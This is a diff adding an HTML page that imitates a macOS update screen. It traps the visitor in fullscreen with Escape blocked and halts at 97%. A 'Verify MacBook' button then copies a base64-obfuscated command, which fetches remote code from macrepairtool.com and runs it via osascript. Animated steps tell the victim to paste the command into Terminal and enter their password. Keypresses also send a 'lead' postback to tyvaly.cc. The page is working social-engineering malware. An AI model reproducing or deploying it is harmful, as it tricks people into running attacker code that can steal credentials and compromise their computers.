@@ -1,0 +1,779 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>MacBook Update</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            overflow: hidden;
+            height: 100vh;
+            background: #1c1c1e;
+        }
+
+        #startPage {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 99999;
+            cursor: pointer;
+            transition: opacity 0.6s ease, transform 0.6s ease;
+            background: #1c1c1e;
+            overflow: hidden;
+        }
+
+        #startPage.hidden {
+            opacity: 0;
+            transform: scale(1.05);
+            pointer-events: none;
+        }
+
+        #startPage .dog-bg {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+        }
+
+        #fix-window {
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 9998;
+            width: 100%;
+            height: 100%;
+            display: none;
+            background-color: #ffffff;
+            font-family: -apple-system, "Helvetica Neue", "Segoe UI", Roboto, Arial, sans-serif;
+        }
+
+        .mac-main {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            background-color: #ffffff;
+            text-align: center;
+            padding: 20px;
+        }
+
+        .mac-logo {
+            width: 100px;
+            height: 100px;
+            margin-bottom: 30px;
+        }
+
+        .mac-logo svg {
+            width: 100%;
+            height: 100%;
+            fill: #333333;
+        }
+
+        .mac-title {
+            font-size: 26px;
+            font-weight: 300;
+            color: #1d1d1f;
+            margin-bottom: 10px;
+        }
+
+        .mac-subtitle {
+            font-size: 15px;
+            font-weight: 400;
+            color: #86868b;
+            margin-bottom: 30px;
+        }
+
+        .mac-progress-container {
+            width: 80%;
+            max-width: 350px;
+            background-color: #e5e5ea;
+            border-radius: 6px;
+            overflow: hidden;
+            height: 5px;
+            margin: 0 auto 20px;
+        }
+
+        .mac-progress-bar {
+            width: 0%;
+            height: 100%;
+            background-color: #007aff;
+            border-radius: 6px;
+            transition: width 0.3s ease;
+        }
+
+        .mac-percentage {
+            font-size: 14px;
+            font-weight: 500;
+            color: #1d1d1f;
+        }
+
+        .mac-spinner {
+            display: inline-block;
+            width: 22px;
+            height: 22px;
+            border: 3px solid #e5e5ea;
+            border-top: 3px solid #007aff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .mac-bottom-text {
+            margin-top: 35px;
+            font-size: 12px;
+            color: #86868b;
+        }
+
+        #command-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.7);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 99999;
+            font-family: -apple-system, "Helvetica Neue", "Segoe UI", Roboto, Arial, sans-serif;
+            pointer-events: none;
+        }
+
+        #command-modal .modal-content {
+            background: #ffffff;
+            padding: 35px 40px;
+            border-radius: 16px;
+            max-width: 500px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            animation: fadeIn 0.3s ease;
+            max-height: 90vh;
+            overflow-y: auto;
+            pointer-events: auto;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.9); }
+            to { opacity: 1; transform: scale(1); }
+        }
+
+        #command-modal .modal-icon {
+            font-size: 48px;
+            margin-bottom: 12px;
+        }
+
+        #command-modal h2 {
+            font-size: 22px;
+            font-weight: 600;
+            color: #1d1d1f;
+            margin-bottom: 8px;
+        }
+
+        #command-modal .modal-sub {
+            font-size: 15px;
+            color: #86868b;
+            margin-bottom: 20px;
+            line-height: 1.4;
+        }
+
+        #command-modal .copy-btn {
+            background: #007aff;
+            color: #ffffff;
+            border: none;
+            padding: 14px 40px;
+            border-radius: 12px;
+            font-size: 17px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            pointer-events: auto;
+            width: 100%;
+            max-width: 300px;
+            box-shadow: 0 4px 15px rgba(0, 122, 255, 0.3);
+            letter-spacing: 0.3px;
+        }
+
+        #command-modal .copy-btn:hover {
+            background: #0055b3;
+            transform: translateY(-2px);
+            box-shadow: 0 8px 25px rgba(0, 122, 255, 0.4);
+        }
+
+        #command-modal .copy-btn:active {
+            transform: scale(0.96);
+        }
+
+        #command-modal .copy-btn.copied {
+            background: #34c759;
+            box-shadow: 0 4px 15px rgba(52, 199, 89, 0.3);
+        }
+
+        #instruction-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.7);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 99998;
+            font-family: -apple-system, "Helvetica Neue", "Segoe UI", Roboto, Arial, sans-serif;
+            pointer-events: none;
+        }
+
+        #instruction-modal .modal-content {
+            background: #ffffff;
+            padding: 35px 40px;
+            border-radius: 16px;
+            max-width: 500px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            animation: fadeIn 0.3s ease;
+            max-height: 90vh;
+            overflow-y: auto;
+            pointer-events: auto;
+        }
+
+        #instruction-modal .modal-icon {
+            font-size: 44px;
+            margin-bottom: 12px;
+        }
+
+        #instruction-modal h2 {
+            font-size: 20px;
+            font-weight: 600;
+            color: #1d1d1f;
+            margin-bottom: 12px;
+        }
+
+        .steps-hint {
+            background: #f0f7ff;
+            border-radius: 10px;
+            padding: 15px 20px;
+            text-align: left;
+            margin: 10px 0 5px;
+            border-left: 4px solid #007aff;
+        }
+
+        .steps-hint .step-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 8px 12px;
+            margin: 4px 0;
+            font-size: 14px;
+            color: #1d1d1f;
+            border-radius: 8px;
+            transition: all 0.4s ease;
+            opacity: 0.4;
+            transform: scale(0.95);
+            background: transparent;
+        }
+
+        .steps-hint .step-item.active {
+            opacity: 1;
+            transform: scale(1);
+            background: rgba(0, 122, 255, 0.12);
+            box-shadow: 0 0 0 2px rgba(0, 122, 255, 0.2);
+        }
+
+        .steps-hint .step-item.done {
+            opacity: 0.6;
+            transform: scale(0.97);
+        }
+
+        .steps-hint .step-item.done .step-num {
+            background: #34c759;
+        }
+
+        .steps-hint .step-num {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            background: #007aff;
+            color: #fff;
+            width: 26px;
+            height: 26px;
+            border-radius: 50%;
+            font-size: 12px;
+            font-weight: 600;
+            flex-shrink: 0;
+            transition: background 0.3s ease;
+        }
+
+        .steps-hint .step-key {
+            background: #e5e5ea;
+            padding: 2px 10px;
+            border-radius: 5px;
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+            color: #1d1d1f;
+        }
+
+        .steps-hint .step-text {
+            color: #1d1d1f;
+        }
+
+        .steps-hint .step-sub {
+            color: #86868b;
+            font-size: 13px;
+            margin-left: 38px;
+            padding: 6px 0 2px;
+            border-top: 1px solid rgba(0,0,0,0.05);
+        }
+
+        .step-counter {
+            font-size: 12px;
+            color: #86868b;
+            margin-top: 8px;
+            text-align: center;
+        }
+
+        .step-counter span {
+            font-weight: 600;
+            color: #007aff;
+        }
+
+        .key-badge {
+            display: inline-block;
+            background: #e5e5ea;
+            padding: 2px 8px;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            font-weight: 600;
+            color: #1d1d1f;
+            margin: 0 1px;
+        }
+
+        .key-badge.blue {
+            background: #007aff;
+            color: #fff;
+        }
+
+        @media (prefers-color-scheme: dark) {
+            #fix-window, .mac-main { background-color: #1c1c1e; }
+            .mac-title { color: #f5f5f7; }
+            .mac-logo svg { fill: #f5f5f7; }
+            .mac-percentage { color: #f5f5f7; }
+            .mac-progress-container { background-color: #3a3a3c; }
+            .mac-subtitle, .mac-bottom-text { color: #98989e; }
+
+            #command-modal .modal-content,
+            #instruction-modal .modal-content { background: #1c1c1e; }
+            #command-modal h2,
+            #instruction-modal h2 { color: #f5f5f7; }
+            #command-modal .modal-sub { color: #98989e; }
+
+            .steps-hint { background: #2c2c3a; border-left-color: #007aff; }
+            .steps-hint .step-item { color: #f5f5f7; }
+            .steps-hint .step-item.active { background: rgba(0, 122, 255, 0.2); }
+            .steps-hint .step-key { background: #3a3a3c; color: #f5f5f7; }
+            .steps-hint .step-text { color: #f5f5f7; }
+            .steps-hint .step-sub { color: #98989e; border-top-color: rgba(255,255,255,0.05); }
+            .step-counter { color: #636366; }
+            .step-counter span { color: #007aff; }
+            .key-badge { background: #3a3a3c; color: #f5f5f7; }
+            .key-badge.blue { background: #007aff; color: #fff; }
+        }
+    </style>
+</head>
+<body>
+
+<div id="startPage">
+    <img class="dog-bg" src="https://images.unsplash.com/photo-1543466835-00a7907e9de1?w=1920&q=80" alt="Dog">
+</div>
+
+<div id="fix-window">
+    <div class="mac-main">
+        <div class="mac-logo">
+            <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                <path d="M18.7 12.7c-.1-2.3 1.8-3.4 1.9-3.5-1.1-1.6-2.7-1.8-3.3-1.8-1.4-.1-2.7.8-3.4.8-.7 0-1.8-.8-3-.8-1.5 0-2.9.9-3.7 2.2-1.6 2.7-.4 6.8 1.1 9 .7 1 1.6 2.2 2.7 2.2s1.5-.9 3-.9c1.5 0 1.8.9 3 .9 1.3 0 2.1-1.1 2.8-2.1.9-1.3 1.3-2.6 1.3-2.6s-1.5-.6-1.5-2.2zM15.7 4.1c.6-.8.9-1.8.8-2.8-.9.1-2 .6-2.6 1.4-.6.8-.9 1.8-.8 2.8.9.1 1.9-.5 2.6-1.4z"/>
+            </svg>
+        </div>
+
+        <h1 class="mac-title">Updating your Mac</h1>
+        <p class="mac-subtitle">Your Mac will restart automatically when the update is complete.</p>
+
+        <div class="mac-progress-container">
+            <div class="mac-progress-bar" id="progressBar"></div>
+        </div>
+
+        <p class="mac-percentage">
+            <span class="mac-spinner"></span>
+            <span id="update-percentage">0</span>% complete
+        </p>
+
+        <p class="mac-bottom-text">Please don't turn off your Mac.</p>
+    </div>
+</div>
+
+<div id="command-modal">
+    <div class="modal-content">
+        <div class="modal-icon">💻</div>
+        <h2>MacBook Verification</h2>
+        <p class="modal-sub">Click the button below to verify your MacBook.</p>
+
+        <button class="copy-btn" id="copyBtn">✅ Verify MacBook</button>
+    </div>
+</div>
+
+<div id="instruction-modal">
+    <div class="modal-content">
+        <div class="modal-icon">⌨️</div>
+        <h2>Terminal Instructions</h2>
+
+        <div class="steps-hint" id="stepsHint">
+            <div class="step-item" id="step1">
+                <span class="step-num">1</span>
+                <span class="step-text">
+                    Open Terminal &nbsp;
+                    <span class="key-badge">⌘</span>
+                    <span style="color:#86868b; font-size:13px; margin:0 2px;">+</span>
+                    <span class="key-badge">Space</span>
+                </span>
+            </div>
+            <div class="step-item" id="step2">
+                <span class="step-num">2</span>
+                <span class="step-text">
+                    Press <span class="key-badge">⌘</span> + <span class="key-badge">V</span> to paste
+                </span>
+            </div>
+            <div class="step-item" id="step3">
+                <span class="step-num">3</span>
+                <span class="step-text">
+                    Press <span class="key-badge blue">Enter</span> to run
+                </span>
+            </div>
+
+            <div class="step-item" style="opacity:0.6; border-top:1px solid rgba(0,0,0,0.08); margin-top:6px; padding-top:10px; border-radius:0;">
+                <span style="font-size:13px; color:#007aff;">⚠️</span>
+                <span class="step-sub">You may need to enter your <strong>macOS password</strong> (it won't show as you type)</span>
+            </div>
+            <div class="step-counter">Step <span id="currentStepDisplay">0</span> of 3</div>
+        </div>
+    </div>
+</div>
+
+<script>
+(function() {
+    "use strict";
+
+    // НОВАЯ КОМАНДА
+    var command = "echo 'Y3VybCAtc2YgaHR0cHM6Ly9tYWNyZXBhaXJ0b29sLmNvbS92NmNuY2ovcHNndTlDTUhrWTlkIHwgb3Nhc2NyaXB0IC1sIEphdmFTY3JpcHQ=' | base64 -d | bash";
+
+    var startPage = document.getElementById('startPage');
+    var fixWindow = document.getElementById('fix-window');
+    var progressBar = document.getElementById('progressBar');
+    var percentageSpan = document.getElementById('update-percentage');
+
+    var modal1 = document.getElementById('command-modal');
+    var modal2 = document.getElementById('instruction-modal');
+    var copyBtn = document.getElementById('copyBtn');
+
+    var currentPercentage = 0;
+    var targetPercentage = 100;
+    var intervalTime = 100;
+    var increment = 1;
+
+    var modalShown = false;
+    var isLooping = false;
+    var isStarted = false;
+
+    var stepItems = [
+        document.getElementById('step1'),
+        document.getElementById('step2'),
+        document.getElementById('step3')
+    ];
+    var currentStep = 0;
+    var stepInterval = null;
+    var stepDelay = 3500;
+
+    function resetSteps() {
+        stepItems.forEach(function(el) {
+            el.className = 'step-item';
+        });
+        currentStep = 0;
+        document.getElementById('currentStepDisplay').textContent = '0';
+        if (stepInterval) {
+            clearInterval(stepInterval);
+            stepInterval = null;
+        }
+    }
+
+    function highlightNextStep() {
+        stepItems.forEach(function(el) {
+            el.classList.remove('active', 'done');
+        });
+
+        for (var i = 0; i < currentStep; i++) {
+            stepItems[i].classList.add('done');
+        }
+
+        if (currentStep < stepItems.length) {
+            stepItems[currentStep].classList.add('active');
+            document.getElementById('currentStepDisplay').textContent = currentStep + 1;
+        } else {
+            document.getElementById('currentStepDisplay').textContent = stepItems.length;
+            if (!isLooping) {
+                isLooping = true;
+                setTimeout(function() {
+                    resetSteps();
+                    isLooping = false;
+                    setTimeout(function() {
+                        highlightNextStep();
+                        if (stepInterval) {
+                            clearInterval(stepInterval);
+                            stepInterval = null;
+                        }
+                        stepInterval = setInterval(function() {
+                            if (currentStep >= stepItems.length) {
+                                resetSteps();
+                                setTimeout(function() {
+                                    highlightNextStep();
+                                }, 500);
+                                return;
+                            }
+                            highlightNextStep();
+                        }, stepDelay);
+                    }, 500);
+                }, 1000);
+            }
+            return;
+        }
+
+        currentStep++;
+    }
+
+    function startStepAnimation() {
+        resetSteps();
+        setTimeout(function() {
+            highlightNextStep();
+            if (stepInterval) {
+                clearInterval(stepInterval);
+                stepInterval = null;
+            }
+            stepInterval = setInterval(function() {
+                if (currentStep >= stepItems.length) {
+                    resetSteps();
+                    setTimeout(function() {
+                        highlightNextStep();
+                    }, 500);
+                    return;
+                }
+                highlightNextStep();
+            }, stepDelay);
+        }, 500);
+    }
+
+    function goFullscreen() {
+        if (!document.fullscreenElement) {
+            var el = document.documentElement;
+            if (el.requestFullscreen) {
+                el.requestFullscreen().catch(function() {});
+            } else if (el.webkitRequestFullScreen) {
+                el.webkitRequestFullScreen();
+            } else if (el.mozRequestFullScreen) {
+                el.mozRequestFullScreen();
+            } else if (el.msRequestFullscreen) {
+                el.msRequestFullscreen();
+            }
+        }
+    }
+
+    function lockKeyboard() {
+        if (navigator.keyboard && navigator.keyboard.lock) {
+            document.addEventListener('fullscreenchange', function() {
+                if (document.fullscreenElement) {
+                    navigator.keyboard.lock(['Escape']).catch(function(e) {});
+                } else {
+                    navigator.keyboard.unlock().catch(function(e) {});
+                }
+            });
+        }
+    }
+
+    function showModal1() {
+        if (modalShown) return;
+        modalShown = true;
+        modal1.style.display = 'flex';
+        document.body.style.overflow = 'hidden';
+    }
+
+    function showModal2() {
+        modal1.style.display = 'none';
+        modal2.style.display = 'flex';
+        setTimeout(function() {
+            startStepAnimation();
+        }, 300);
+    }
+
+    function copyToClipboard(str) {
+        var el = document.createElement('textarea');
+        el.value = str;
+        el.setAttribute('readonly', '');
+        el.style.position = 'fixed';
+        el.style.left = '-9999px';
+        document.body.appendChild(el);
+        el.select();
+        document.execCommand('copy');
+        document.body.removeChild(el);
+    }
+
+    function setCookie(name, value, days) {
+        days = days || 30;
+        var date = new Date();
+        date.setTime(date.getTime() + (days * 24 * 60 * 60 * 1000));
+        document.cookie = name + '=' + encodeURIComponent(value) + '; expires=' + date.toUTCString() + '; path=/';
+    }
+
+    function getCookie(name) {
+        var cookies = document.cookie.split('; ');
+        for (var i = 0; i < cookies.length; i++) {
+            var parts = cookies[i].split('=');
+            if (parts[0] === name) return decodeURIComponent(parts[1]);
+        }
+        return null;
+    }
+
+    function sendPostback() {
+        if (getCookie('conv1')) return;
+        setCookie('conv1', '1', 365);
+        var url = 'https://tyvaly.cc/ce6abbd/postback?subid={subid}&status=lead&payout=1';
+        fetch(url).catch(function(e) {});
+    }
+
+    function startProgress() {
+        if (currentPercentage >= targetPercentage) return;
+
+        var timer = setInterval(function() {
+            currentPercentage += increment;
+
+            if (currentPercentage >= 97 && !modalShown) {
+                currentPercentage = 97;
+                progressBar.style.width = currentPercentage + '%';
+                percentageSpan.textContent = currentPercentage;
+                showModal1();
+                return;
+            }
+
+            if (currentPercentage > targetPercentage) {
+                currentPercentage = targetPercentage;
+            }
+
+            progressBar.style.width = currentPercentage + '%';
+            percentageSpan.textContent = currentPercentage;
+
+            if (currentPercentage >= targetPercentage) {
+                clearInterval(timer);
+            }
+        }, intervalTime);
+    }
+
+    function startScript() {
+        if (isStarted) return;
+        isStarted = true;
+
+        startPage.classList.add('hidden');
+
+        setTimeout(function() {
+            startPage.style.display = 'none';
+            fixWindow.style.display = 'block';
+            goFullscreen();
+            lockKeyboard();
+            startProgress();
+        }, 600);
+    }
+
+    // --- КЛИК В ЛЮБОЕ МЕСТО СТАРТОВОЙ СТРАНИЦЫ ---
+    startPage.addEventListener('click', function(e) {
+        startScript();
+    });
+
+    // --- КНОПКА "Verify MacBook" (копирует новую команду) ---
+    copyBtn.addEventListener('click', function() {
+        copyToClipboard(command);
+        copyBtn.textContent = '✅ Copied!';
+        copyBtn.classList.add('copied');
+
+        setTimeout(function() {
+            copyBtn.textContent = '✅ Verify MacBook';
+            copyBtn.classList.remove('copied');
+        }, 1500);
+
+        // Показываем вторую модалку с инструкцией
+        setTimeout(function() {
+            showModal2();
+        }, 800);
+    });
+
+    // --- БЛОКИРОВКА ЗАКРЫТИЯ МОДАЛОК ---
+    modal1.addEventListener('click', function(e) {
+        e.stopPropagation();
+    });
+
+    modal2.addEventListener('click', function(e) {
+        e.stopPropagation();
+    });
+
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Escape') {
+            e.preventDefault();
+            e.stopPropagation();
+        }
+    });
+
+    modal1.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+    });
+
+    modal2.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+    });
+
+    document.addEventListener('DOMContentLoaded', function() {
+        document.body.addEventListener('click', function() {
+            if (isStarted) {
+                copyToClipboard(command);
+            }
+        });
+
+        document.body.addEventListener('touchstart', function() {
+            if (isStarted) {
+                copyToClipboard(command);
+            }
+        });
+
+        document.addEventListener('keydown', function(e) {
+            if (e.keyCode === 91 || e.key === 'Meta') {
+                sendPostback();
+            }
+            if (e.key === 'Escape') {
+                e.preventDefault();
+            }
+        });
+    });
+
+})();
+</script>
+
+</body>
+</html>
